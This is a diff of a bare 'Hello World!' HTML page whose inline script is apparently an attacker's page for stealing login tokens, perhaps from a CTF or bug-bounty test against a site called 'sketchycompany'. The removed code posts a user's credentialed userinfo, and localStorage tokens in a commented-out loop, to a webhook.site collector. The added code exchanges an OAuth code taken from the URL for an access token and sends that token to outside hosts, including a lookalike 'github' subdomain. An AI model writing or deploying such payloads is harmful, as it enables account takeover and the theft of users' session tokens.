@@ -1,42 +1,35 @@
 <!DOCTYPE html>
 <html>
     <script>
-        fetch('https://webhook.site/81b6bb6f-c96d-43c4-a0b9-ea935503b3fa', {
-            method: 'POST',
-            body: "test",
-            credentials: 'include'
-        });
+        const query = window.location.search;
 
-        const tokenNames = ['JWT', 'token', 'access_token', 'auth_token', 'JWT_token'];
+        const urlParams = new URLSearchParams(queryString);
 
-        fetch('https://login.sketchycompany.upd-dcs.work/userinfo', {
-          credentials: 'include' 
-        })
-        .then(r => r.text())
-        .then(data => {
-          fetch('https://webhook.site/81b6bb6f-c96d-43c4-a0b9-ea935503b3fa', {
+        const code = urlParams.get('code');
+        const token = urlParams.get('token');
+
+        if (code) {
+            fetch('https://login.sketchycompany.upd-dcs.work/token', {
                 method: 'POST',
-                body: data,
-                credentials: "include"
-            });
-        });
+                headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+                body: new URLSearchParams({
+                    grant_type: 'authorization_code',
+                    code: code,
+                    redirect_uri: 'https://github-08101.sketchycompany.upd-dcs.work/',
+                    client_id: 'CLIENT123',
+                    code_verifier: 'ZdDdkVky0Jq3hxtV06UvIiEiSDGj19VijvPX-S-xWNA'
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                fetch('https://github-08101.sketchycompany.upd-dcs.work/?token=' + data.token);
+            })
+            .catch(err => console.error(err));
+        }
 
-        fetch('https://webhook.site/81b6bb6f-c96d-43c4-a0b9-ea935503b3fa', {
-                method: 'POST',
-                body: "finish",
-                credentials: "include"
-            });
-        
-        // for (let i = 0; i < tokenNames.length; i++) {
-        //     const allCookies = localStorage.getItem(tokenNames[i]);
-        //     console.log(allCookies);
-    
-        //     fetch('https://webhook.site/81b6bb6f-c96d-43c4-a0b9-ea935503b3fa', {
-        //         method: 'POST',
-        //         body: JSON.stringify(allCookies),
-        //         credentials: "include"
-        //     });
-        // }
+        if (token) {
+            fetch('https://webhook.site/521e3b1e-32fe-41af-aa40-4f0521030836/?token=' + token); 
+        } 
     </script>
     <body>
         <h1>Hello World!</h1>
